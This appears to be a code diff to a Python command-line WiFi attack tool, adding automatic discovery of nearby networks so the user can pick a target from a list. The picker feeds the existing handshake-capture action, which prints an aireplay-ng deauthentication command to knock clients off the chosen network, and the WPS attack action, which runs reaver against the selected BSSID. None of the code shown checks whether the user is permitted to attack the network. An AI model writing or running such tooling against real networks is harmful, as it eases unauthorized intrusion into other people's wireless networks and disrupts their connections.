@@ -273,6 +273,136 @@ def wifi_preflight() -> bool:
 
 
 # --------------------------------------------------------------------------- #
+# Network discovery — auto-list nearby WiFi so the user can just pick one
+# --------------------------------------------------------------------------- #
+
+def _parse_nmcli(text: str) -> List[dict]:
+    nets = []
+    for line in text.splitlines():
+        parts = re.split(r"(?<!\\):", line)  # nmcli escapes colons inside BSSID
+        if len(parts) < 4:
+            continue
+        bssid = parts[0].replace("\\:", ":")
+        if is_bssid(bssid):
+            nets.append({"bssid": bssid.upper(), "essid": parts[1] or "<hidden>",
+                         "channel": parts[2] or "?", "enc": parts[3] or "OPEN"})
+    return nets
+
+
+def _parse_iw_scan(text: str) -> List[dict]:
+    nets, cur = [], None
+    for line in text.splitlines():
+        m = re.match(r"\s*BSS\s+([0-9a-fA-F:]{17})", line)
+        if m:
+            if cur:
+                nets.append(cur)
+            cur = {"bssid": m.group(1).upper(), "essid": "<hidden>",
+                   "channel": "?", "enc": "OPEN"}
+            continue
+        if not cur:
+            continue
+        s = line.strip()
+        if s.startswith("SSID:"):
+            cur["essid"] = s[5:].strip() or "<hidden>"
+        elif "primary channel:" in s:
+            cur["channel"] = s.split(":")[-1].strip()
+        elif s.startswith("DS Parameter set: channel"):
+            cur["channel"] = s.split("channel")[-1].strip()
+        elif "RSN:" in s or "WPA:" in s:
+            cur["enc"] = "WPA/WPA2"
+    if cur:
+        nets.append(cur)
+    return nets
+
+
+def _parse_airodump_csv(text: str) -> List[dict]:
+    nets = []
+    for line in text.splitlines():
+        cols = [c.strip() for c in line.split(",")]
+        if len(cols) >= 14 and is_bssid(cols[0]):
+            nets.append({"bssid": cols[0].upper(), "essid": cols[13] or "<hidden>",
+                         "channel": cols[3] or "?", "enc": (cols[5] or "OPEN").strip()})
+    return nets
+
+
+def scan_wifi(iface: Optional[str] = None) -> List[dict]:
+    """Return nearby networks via whatever backend works here. [] if none."""
+    # 1) nmcli — managed mode, no monitor needed, easiest to parse
+    if shutil.which("nmcli"):
+        try:
+            r = subprocess.run(
+                ["nmcli", "-t", "-f", "BSSID,SSID,CHAN,SECURITY", "dev", "wifi", "list"],
+                capture_output=True, text=True, timeout=25)
+            nets = _parse_nmcli(r.stdout)
+            if nets:
+                return nets
+        except Exception:  # noqa: BLE001
+            pass
+    # 2) iw scan — managed mode, needs iface + root
+    if iface and shutil.which("iw"):
+        try:
+            r = subprocess.run(["iw", "dev", iface, "scan"],
+                               capture_output=True, text=True, timeout=35)
+            nets = _parse_iw_scan(r.stdout)
+            if nets:
+                return nets
+        except Exception:  # noqa: BLE001
+            pass
+    # 3) airodump-ng — monitor mode; short timed capture to CSV
+    if iface and shutil.which("airodump-ng"):
+        prefix = "/tmp/.wifi_scan"
+        for ext in ("-01.csv", "-01.cap", "-01.kismet.csv", "-01.kismet.netxml"):
+            try:
+                os.remove(prefix + ext)
+            except OSError:
+                pass
+        try:
+            subprocess.run(["airodump-ng", iface, "-w", prefix,
+                            "--output-format", "csv"],
+                           capture_output=True, text=True, timeout=12)
+        except subprocess.TimeoutExpired:
+            pass  # expected — we let it run a few seconds then stop
+        except Exception:  # noqa: BLE001
+            return []
+        try:
+            with open(prefix + "-01.csv") as fh:
+                return _parse_airodump_csv(fh.read())
+        except OSError:
+            pass
+    return []
+
+
+def pick_network(iface: Optional[str] = None) -> Optional[dict]:
+    """Auto-scan and let the user choose a network. None -> caller asks manually."""
+    print(dim("  Scanning for nearby networks (a few seconds)..."))
+    nets = scan_wifi(iface)
+    if not nets:
+        print(yellow("  * Couldn't auto-list networks here — no working scan backend "
+                     "(the OS/hardware blocks scanning in this environment)."))
+        return None
+    dedup = {n["bssid"]: n for n in nets}
+    nets = sorted(dedup.values(), key=lambda n: n["essid"].lower())
+    print(bold(f"\n  Found {len(nets)} network(s):"))
+    print(dim(f"    {'#':>2}  {'ESSID':<22} {'CH':>3}  {'ENC':<10} BSSID"))
+    for i, n in enumerate(nets, 1):
+        print(f"    {cyan(f'{i:>2}')}  {n['essid'][:22]:<22} {str(n['channel']):>3}  "
+              f"{n['enc'][:10]:<10} {n['bssid']}")
+    while True:
+        raw = input(cyan("  ? ") + "Select network # "
+                    + dim("(or 'm' to type a BSSID manually)") + ": ").strip().lower()
+        if raw == "m":
+            return None
+        if raw.isdigit() and 1 <= int(raw) <= len(nets):
+            return nets[int(raw) - 1]
+        print(red("  ! Invalid choice."))
+
+
+def _channel_of(net: dict) -> str:
+    ch = str(net.get("channel", "")).strip()
+    return ch if ch.isdigit() else str(ask_int("Channel", 1, 196))
+
+
+# --------------------------------------------------------------------------- #
 # Actions
 # --------------------------------------------------------------------------- #
 
@@ -312,8 +442,13 @@ def capture_handshake():
     if not wifi_preflight():
         return
     iface = pick_interface("Monitor interface")
-    bssid = ask("Target BSSID (aa:bb:cc:dd:ee:ff):", is_bssid, "Bad BSSID.")
-    channel = ask_int("Channel", 1, 196)
+    net = pick_network(iface)
+    if net:
+        bssid, channel = net["bssid"], _channel_of(net)
+        print(green(f"  Selected {net['essid']} — {bssid} on channel {channel}"))
+    else:
+        bssid = ask("Target BSSID (aa:bb:cc:dd:ee:ff):", is_bssid, "Bad BSSID.")
+        channel = str(ask_int("Channel", 1, 196))
     out = ask("Output file prefix (e.g. /tmp/cap):").replace(" ", "_")
     print(yellow("  Tip: in a SECOND terminal, force a reconnect to grab the handshake:"))
     print(dim(f"       aireplay-ng -0 5 -a {bssid} {iface}"))
@@ -370,7 +505,12 @@ def wps_attack():
     if not wifi_preflight():
         return
     iface = pick_interface("Monitor interface")
-    bssid = ask("Target BSSID:", is_bssid, "Bad BSSID.")
+    net = pick_network(iface)
+    if net:
+        bssid = net["bssid"]
+        print(green(f"  Selected {net['essid']} — {bssid}"))
+    else:
+        bssid = ask("Target BSSID:", is_bssid, "Bad BSSID.")
     run(["reaver", "-i", iface, "-b", bssid, "-vv"])
 
 
